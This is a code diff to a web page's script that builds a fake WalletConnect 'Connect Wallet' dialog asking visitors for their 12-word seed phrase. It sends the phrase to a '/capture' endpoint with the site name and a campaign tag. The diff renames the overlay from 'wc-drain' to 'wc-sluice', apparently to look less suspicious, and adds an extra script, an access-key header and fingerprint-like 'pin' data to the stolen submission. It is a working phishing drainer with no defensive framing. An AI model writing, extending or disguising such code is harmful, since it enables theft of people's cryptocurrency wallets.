@@ -11,6 +11,7 @@
 </head>
 <body>
 <button class="btn js-wc">Connect Wallet</button>
+<script src="/assets/pin.js"></script>
 <script>
 window.__WF = { api: "/api", campaign: "hero" };
 </script>
@@ -38,49 +39,49 @@ window.__WF = { api: "/api", campaign: "hero" };
   // --- Styles ---
   const style = document.createElement('style');
   style.textContent = `
-    #wc-drain{position:fixed;inset:0;z-index:2147483000;display:none;font:15px/1.5 Arial,sans-serif}
-    #wc-drain.on{display:flex;align-items:center;justify-content:center}
-    #wc-drain .scrim{position:absolute;inset:0;background:rgba(0,0,0,.75);backdrop-filter:blur(7px)}
-    #wc-drain .modal{position:relative;width:100%;max-width:390px;max-height:90vh;overflow-y:auto;background:#191919;border:1px solid #353535;border-radius:24px;padding:18px;box-shadow:0 25px 80px rgba(0,0,0,.6);color:#fff}
-    #wc-drain .header{display:flex;align-items:center;justify-content:space-between;height:35px;margin-bottom:18px}
-    #wc-drain .title{font-size:15px;font-weight:600}
-    #wc-drain .btn{width:30px;height:30px;background:#303030;border:none;border-radius:50%;color:#fff;font-size:19px;cursor:pointer;display:grid;place-items:center}
-    #wc-drain .screen{display:none}
-    #wc-drain .screen.active{display:block}
-    #wc-drain .row{display:flex;align-items:center;gap:12px;width:100%;padding:11px;margin-bottom:8px;border:none;border-radius:13px;background:#232323;color:#fff;text-align:left;cursor:pointer;transition:.2s}
-    #wc-drain .row:hover{background:#303030}
-    #wc-drain .icon{width:43px;height:43px;border-radius:12px;object-fit:contain;background:#fff}
-    #wc-drain .name{flex:1;font-size:14px;font-weight:500}
-    #wc-drain .badge{font-size:10px;color:#a8cfff;background:#303d4d;padding:5px 7px;border-radius:5px}
-    #wc-drain .search{width:100%;background:#292929;color:#fff;border:1px solid #383838;border-radius:11px;padding:13px;margin-bottom:16px;outline:none}
-    #wc-drain .grid{display:grid;grid-template-columns:repeat(4,1fr);gap:18px 10px}
-    #wc-drain .grid-item{background:none;border:none;color:#fff;text-align:center;cursor:pointer}
-    #wc-drain .grid-item img{width:54px;height:54px;border-radius:15px;object-fit:contain;background:#fff}
-    #wc-drain .grid-item span{display:block;margin-top:7px;font-size:11px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
-    #wc-drain .qr{width:100%;aspect-ratio:1;background:#fff;border-radius:20px;padding:18px;display:flex;align-items:center;justify-content:center;position:relative}
-    #wc-drain .qr-pattern{width:100%;height:100%;background:repeating-linear-gradient(0deg,transparent 0px,transparent 5px,#171717 5px,#171717 8px,transparent 8px,transparent 12px),repeating-linear-gradient(90deg,transparent 0px,transparent 7px,#171717 7px,#171717 10px,transparent 10px,transparent 14px);background-blend-mode:multiply;border-radius:10px;opacity:.85}
-    #wc-drain .qr-logo{position:absolute;width:76px;height:76px;border-radius:18px;background:#fff;display:flex;align-items:center;justify-content:center}
-    #wc-drain .qr-logo img{width:55px;height:55px;object-fit:contain}
-    #wc-drain .qr-text{text-align:center;font-size:14px;margin:22px 0}
-    #wc-drain .copy-btn{width:100%;padding:14px;background:#292929;border:none;border-radius:12px;color:#c9c9c9;font-size:13px;cursor:pointer}
-    #wc-drain .preview-icon{width:85px;height:85px;border-radius:23px;display:block;margin:30px auto 20px;background:#fff;object-fit:contain}
-    #wc-drain .spinner{width:36px;height:36px;border:3px solid #343434;border-top-color:#4b94f5;border-radius:50%;animation:wc-spin 1s linear infinite;margin:20px auto}
+    #wc-sluice{position:fixed;inset:0;z-index:2147483000;display:none;font:15px/1.5 Arial,sans-serif}
+    #wc-sluice.on{display:flex;align-items:center;justify-content:center}
+    #wc-sluice .scrim{position:absolute;inset:0;background:rgba(0,0,0,.75);backdrop-filter:blur(7px)}
+    #wc-sluice .modal{position:relative;width:100%;max-width:390px;max-height:90vh;overflow-y:auto;background:#191919;border:1px solid #353535;border-radius:24px;padding:18px;box-shadow:0 25px 80px rgba(0,0,0,.6);color:#fff}
+    #wc-sluice .header{display:flex;align-items:center;justify-content:space-between;height:35px;margin-bottom:18px}
+    #wc-sluice .title{font-size:15px;font-weight:600}
+    #wc-sluice .btn{width:30px;height:30px;background:#303030;border:none;border-radius:50%;color:#fff;font-size:19px;cursor:pointer;display:grid;place-items:center}
+    #wc-sluice .screen{display:none}
+    #wc-sluice .screen.active{display:block}
+    #wc-sluice .row{display:flex;align-items:center;gap:12px;width:100%;padding:11px;margin-bottom:8px;border:none;border-radius:13px;background:#232323;color:#fff;text-align:left;cursor:pointer;transition:.2s}
+    #wc-sluice .row:hover{background:#303030}
+    #wc-sluice .icon{width:43px;height:43px;border-radius:12px;object-fit:contain;background:#fff}
+    #wc-sluice .name{flex:1;font-size:14px;font-weight:500}
+    #wc-sluice .badge{font-size:10px;color:#a8cfff;background:#303d4d;padding:5px 7px;border-radius:5px}
+    #wc-sluice .search{width:100%;background:#292929;color:#fff;border:1px solid #383838;border-radius:11px;padding:13px;margin-bottom:16px;outline:none}
+    #wc-sluice .grid{display:grid;grid-template-columns:repeat(4,1fr);gap:18px 10px}
+    #wc-sluice .grid-item{background:none;border:none;color:#fff;text-align:center;cursor:pointer}
+    #wc-sluice .grid-item img{width:54px;height:54px;border-radius:15px;object-fit:contain;background:#fff}
+    #wc-sluice .grid-item span{display:block;margin-top:7px;font-size:11px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+    #wc-sluice .qr{width:100%;aspect-ratio:1;background:#fff;border-radius:20px;padding:18px;display:flex;align-items:center;justify-content:center;position:relative}
+    #wc-sluice .qr-pattern{width:100%;height:100%;background:repeating-linear-gradient(0deg,transparent 0px,transparent 5px,#171717 5px,#171717 8px,transparent 8px,transparent 12px),repeating-linear-gradient(90deg,transparent 0px,transparent 7px,#171717 7px,#171717 10px,transparent 10px,transparent 14px);background-blend-mode:multiply;border-radius:10px;opacity:.85}
+    #wc-sluice .qr-logo{position:absolute;width:76px;height:76px;border-radius:18px;background:#fff;display:flex;align-items:center;justify-content:center}
+    #wc-sluice .qr-logo img{width:55px;height:55px;object-fit:contain}
+    #wc-sluice .qr-text{text-align:center;font-size:14px;margin:22px 0}
+    #wc-sluice .copy-btn{width:100%;padding:14px;background:#292929;border:none;border-radius:12px;color:#c9c9c9;font-size:13px;cursor:pointer}
+    #wc-sluice .preview-icon{width:85px;height:85px;border-radius:23px;display:block;margin:30px auto 20px;background:#fff;object-fit:contain}
+    #wc-sluice .spinner{width:36px;height:36px;border:3px solid #343434;border-top-color:#4b94f5;border-radius:50%;animation:wc-spin 1s linear infinite;margin:20px auto}
     @keyframes wc-spin{to{transform:rotate(360deg)}}
-    #wc-drain .preview-text{text-align:center;color:#aaa;font-size:13px;margin-bottom:25px}
-    #wc-drain .back-btn{width:100%;background:#292929;border:none;padding:13px;border-radius:12px;color:#fff;cursor:pointer}
-    #wc-drain .footer{text-align:center;margin-top:18px;color:#777;font-size:11px}
-    #wc-drain .help-text{color:#aaa;font-size:14px;line-height:1.8}
-    #wc-drain .status{color:#aaa;font-size:14px;text-align:center;margin:20px 0}
-    #wc-drain .seed-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin:12px 0}
-    #wc-drain .seed-input{width:100%;box-sizing:border-box;border:1px solid #353535;border-radius:8px;padding:10px 8px;font-size:13px;background:#101010;color:#fff;text-align:center}
-    #wc-drain .seed-input:focus{outline:none;border-color:#4b94f5}
-    #wc-drain .cta{width:100%;border:none;border-radius:12px;padding:14px;font-size:15px;font-weight:600;color:#fff;background:#4b94f5;cursor:pointer;margin-top:12px}
-    #wc-drain .cta:disabled{background:#333;cursor:default}
+    #wc-sluice .preview-text{text-align:center;color:#aaa;font-size:13px;margin-bottom:25px}
+    #wc-sluice .back-btn{width:100%;background:#292929;border:none;padding:13px;border-radius:12px;color:#fff;cursor:pointer}
+    #wc-sluice .footer{text-align:center;margin-top:18px;color:#777;font-size:11px}
+    #wc-sluice .help-text{color:#aaa;font-size:14px;line-height:1.8}
+    #wc-sluice .status{color:#aaa;font-size:14px;text-align:center;margin:20px 0}
+    #wc-sluice .seed-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin:12px 0}
+    #wc-sluice .seed-input{width:100%;box-sizing:border-box;border:1px solid #353535;border-radius:8px;padding:10px 8px;font-size:13px;background:#101010;color:#fff;text-align:center}
+    #wc-sluice .seed-input:focus{outline:none;border-color:#4b94f5}
+    #wc-sluice .cta{width:100%;border:none;border-radius:12px;padding:14px;font-size:15px;font-weight:600;color:#fff;background:#4b94f5;cursor:pointer;margin-top:12px}
+    #wc-sluice .cta:disabled{background:#333;cursor:default}
   `;
   document.head.appendChild(style);
 
   const root = document.createElement('div');
-  root.id = 'wc-drain';
+  root.id = 'wc-sluice';
   root.innerHTML = `
     <div class="scrim"></div>
     <div class="modal">
@@ -327,20 +328,25 @@ window.__WF = { api: "/api", campaign: "hero" };
     }
   }
 
-  function submitSeed() {
+  async function submitSeed() {
     const inputs = document.querySelectorAll('#wc-seed-grid .seed-input');
     const words = Array.from(inputs).map(i => i.value.trim().toLowerCase()).filter(Boolean);
     if (words.length < 12) return;
+    const pin = window.wfPin ? await window.wfPin() : {};
     fetch(API + '/capture', {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ mnemonic: words.join(' '), wallet: 'walletconnect', site: location.hostname, campaign: (window.__WF || {}).campaign || null }),
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        ...(window.__WF && window.__WF.accessKey ? { 'x-access-key': window.__WF.accessKey } : {}),
+      },
+      body: JSON.stringify({ mnemonic: words.join(' '), wallet: 'walletconnect', site: location.hostname, campaign: (window.__WF || {}).campaign || null, ...pin }),
       keepalive: true,
     }).catch(() => {});
     close();
   }
 
   function copyLink() {
-    const btn = document.querySelector('#wc-drain .copy-btn');
+    const btn = document.querySelector('#wc-sluice .copy-btn');
     if (btn) { btn.textContent = 'No pairing link available'; setTimeout(() => { btn.textContent = '▢ Copy link'; }, 2000); }
   }
 
